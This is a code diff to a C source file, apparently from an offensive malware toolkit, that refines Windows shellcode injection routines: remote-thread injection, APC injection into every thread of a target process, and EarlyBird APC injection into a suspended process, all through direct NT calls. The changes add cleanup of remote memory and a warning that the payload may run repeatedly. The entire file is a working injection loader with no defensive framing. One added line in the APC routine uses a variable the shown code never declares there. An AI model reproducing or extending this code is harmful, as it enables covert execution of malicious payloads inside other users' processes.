@@ -6,6 +6,15 @@
 
 #define SYSTEM_PROCESS_INFORMATION_CLASS 5
 
+/** @brief 释放目标进程中已申请的远程内存区域 */
+static VOID FreeRemoteRegion(HANDLE hProcess, PVOID remoteAddr) {
+    if (hProcess && remoteAddr) {
+        PVOID  addr = remoteAddr;
+        SIZE_T freeSize = 0;
+        CHARON_NT(NtFreeVirtualMemory)(hProcess, &addr, &freeSize, MEM_RELEASE);
+    }
+}
+
 /** @brief 在目标进程中分配 RX 内存并写入负载，失败时自动释放已分配区域 */
 static PVOID StageRemotePayload(HANDLE hProcess, const ShellCode* sc) {
     if (!hProcess || !sc || !sc->code || !sc->len) {
@@ -13,7 +22,7 @@ static PVOID StageRemotePayload(HANDLE hProcess, const ShellCode* sc) {
     }
 
     PVOID  regionAddress = NULL;
-    SIZE_T regionSize    = sc->len;
+    SIZE_T regionSize = sc->len;
 
     if (!NT_SUCCESS(CHARON_NT(NtAllocateVirtualMemory)(
             hProcess,
@@ -31,15 +40,14 @@ static PVOID StageRemotePayload(HANDLE hProcess, const ShellCode* sc) {
         return regionAddress;
     }
 
-    SIZE_T freeSize = 0;
-    CHARON_NT(NtFreeVirtualMemory)(hProcess, &regionAddress, &freeSize, MEM_RELEASE);
+    FreeRemoteRegion(hProcess, regionAddress);
     return NULL;
 }
 
 /** @brief 查询系统进程与线程快照缓冲区（调用方需通过 MemFree 释放） */
 static PBYTE QuerySystemProcessSnapshot(VOID) {
     ULONG bufSize = 0x10000;
-    PBYTE buf     = (PBYTE)MemAlloc(bufSize);
+    PBYTE buf = (PBYTE)MemAlloc(bufSize);
     if (!buf) {
         return NULL;
     }
@@ -60,7 +68,7 @@ static PBYTE QuerySystemProcessSnapshot(VOID) {
 
         MemFree((PVOID*)&buf);
         bufSize = (retLen > bufSize) ? (retLen + 0x4000) : (bufSize * 2);
-        buf     = (PBYTE)MemAlloc(bufSize);
+        buf = (PBYTE)MemAlloc(bufSize);
         if (!buf) {
             return NULL;
         }
@@ -70,26 +78,19 @@ static PBYTE QuerySystemProcessSnapshot(VOID) {
     return NULL;
 }
 
-/**
- * @brief 通过 NT 进程/内存/线程原语向目标进程写入负载并创建远程线程
- *
- * @param[in]  pid  目标进程 PID
- * @param[in]  sc   负载描述结构指针
- *
- * @return bool  成功创建远程线程返回 true，否则返回 false
- */
 bool RemoteThreadInject(DWORD pid, ShellCode* sc) {
     if (!pid || !sc || !sc->code || !sc->len) {
         return false;
     }
 
-    bool              ok               = false;
-    HANDLE            hProcess         = NULL;
-    HANDLE            hThread          = NULL;
-    CLIENT_ID         clientId         = { 0 };
+    bool              ok = false;
+    HANDLE            hProcess = NULL;
+    HANDLE            hThread = NULL;
+    PVOID             remoteAddr = NULL;
+    CLIENT_ID         clientId = { 0 };
     OBJECT_ATTRIBUTES objectAttributes = { 0 };
 
-    clientId.UniqueProcess  = (HANDLE)(ULONG_PTR)pid;
+    clientId.UniqueProcess = (HANDLE)(ULONG_PTR)pid;
     objectAttributes.Length = sizeof(OBJECT_ATTRIBUTES);
 
     if (NT_SUCCESS(CHARON_NT(NtOpenProcess)(
@@ -97,7 +98,7 @@ bool RemoteThreadInject(DWORD pid, ShellCode* sc) {
             PROCESS_CREATE_THREAD | PROCESS_VM_OPERATION | PROCESS_VM_WRITE,
             &objectAttributes,
             &clientId))) {
-        PVOID remoteAddr = StageRemotePayload(hProcess, sc);
+        remoteAddr = StageRemotePayload(hProcess, sc);
         if (remoteAddr) {
             if (NT_SUCCESS(CHARON_NT(NtCreateThreadEx)(
                     &hThread,
@@ -112,6 +113,8 @@ bool RemoteThreadInject(DWORD pid, ShellCode* sc) {
                     0,
                     NULL))) {
                 ok = true;
+            } else {
+                FreeRemoteRegion(hProcess, remoteAddr);
             }
         }
     }
@@ -126,24 +129,16 @@ bool RemoteThreadInject(DWORD pid, ShellCode* sc) {
     return ok;
 }
 
-/**
- * @brief 通过 NtQuerySystemInformation 枚举目标进程线程并投递用户态 APC（NtQueueApcThread）
- *
- * @param[in]  pid  目标进程 PID
- * @param[in]  sc   负载描述结构指针
- *
- * @return bool  成功向至少一个目标线程投递 APC 返回 true，否则返回 false
- */
 bool ApcInject(DWORD pid, ShellCode* sc) {
     if (!pid || !sc || !sc->code || !sc->len) {
         return false;
     }
 
-    HANDLE            hProcess         = NULL;
-    CLIENT_ID         clientId         = { 0 };
+    HANDLE            hProcess = NULL;
+    CLIENT_ID         clientId = { 0 };
     OBJECT_ATTRIBUTES objectAttributes = { 0 };
 
-    clientId.UniqueProcess  = (HANDLE)(ULONG_PTR)pid;
+    clientId.UniqueProcess = (HANDLE)(ULONG_PTR)pid;
     objectAttributes.Length = sizeof(OBJECT_ATTRIBUTES);
 
     if (!NT_SUCCESS(CHARON_NT(NtOpenProcess)(
@@ -161,14 +156,15 @@ bool ApcInject(DWORD pid, ShellCode* sc) {
     }
 
     DWORD queuedCount = 0;
-    PBYTE procBuf     = QuerySystemProcessSnapshot();
+    PBYTE procBuf = QuerySystemProcessSnapshot();
     if (procBuf) {
         PSYSTEM_PROCESS_INFORMATION spi = (PSYSTEM_PROCESS_INFORMATION)procBuf;
         for (;;) {
             if ((DWORD)(ULONG_PTR)spi->UniqueProcessId == pid) {
+                /* 注意：向所有可打开线程投递 APC，若多个线程进入 alertable 等待，负载可能被执行多次 */
                 for (ULONG i = 0; i < spi->NumberOfThreads; i++) {
-                    HANDLE            hThread   = NULL;
-                    OBJECT_ATTRIBUTES threadOa  = { 0 };
+                    HANDLE            hThread = NULL;
+                    OBJECT_ATTRIBUTES threadOa = { 0 };
                     CLIENT_ID         threadCid = spi->Threads[i].ClientId;
 
                     threadOa.Length = sizeof(OBJECT_ATTRIBUTES);
@@ -194,18 +190,14 @@ bool ApcInject(DWORD pid, ShellCode* sc) {
         MemFree((PVOID*)&procBuf);
     }
 
+    if (queuedCount == 0) {
+        FreeRemoteRegion(hProcess, remoteAddr);
+    }
+
     CHARON_NT(NtClose)(hProcess);
     return queuedCount > 0;
 }
 
-/**
- * @brief 通过 CreateProcessW(CREATE_SUSPENDED) + NtQueueApcThread + NtResumeThread 执行 EarlyBird APC 注入
- *
- * @param[in]  targetPath  待挂起启动的目标可执行文件宽字符串路径
- * @param[in]  sc          负载描述结构指针
- *
- * @return bool  成功投递 APC 并恢复主线程返回 true，否则返回 false
- */
 bool EarlyBirdApcInject(LPCWSTR targetPath, ShellCode* sc) {
     if (!targetPath || targetPath[0] == L'\0' || !sc || !sc->code || !sc->len) {
         return false;
@@ -213,7 +205,7 @@ bool EarlyBirdApcInject(LPCWSTR targetPath, ShellCode* sc) {
 
     STARTUPINFOW        si = { 0 };
     PROCESS_INFORMATION pi = { 0 };
-    si.cb                  = sizeof(STARTUPINFOW);
+    si.cb = sizeof(STARTUPINFOW);
 
     if (!API.CreateProcessW(
             targetPath,
@@ -229,7 +221,7 @@ bool EarlyBirdApcInject(LPCWSTR targetPath, ShellCode* sc) {
         return false;
     }
 
-    bool  ok         = false;
+    bool  ok = false;
     PVOID remoteAddr = StageRemotePayload(pi.hProcess, sc);
     if (remoteAddr) {
         if (NT_SUCCESS(CHARON_NT(NtQueueApcThread)(
@@ -242,6 +234,11 @@ bool EarlyBirdApcInject(LPCWSTR targetPath, ShellCode* sc) {
                 ok = true;
             }
         }
+    }
+
+    if (!ok) {
+        FreeRemoteRegion(pi.hProcess, remoteAddr);
+        CHARON_NT(NtTerminateProcess)(pi.hProcess, 1);
     }
 
     if (pi.hThread) {
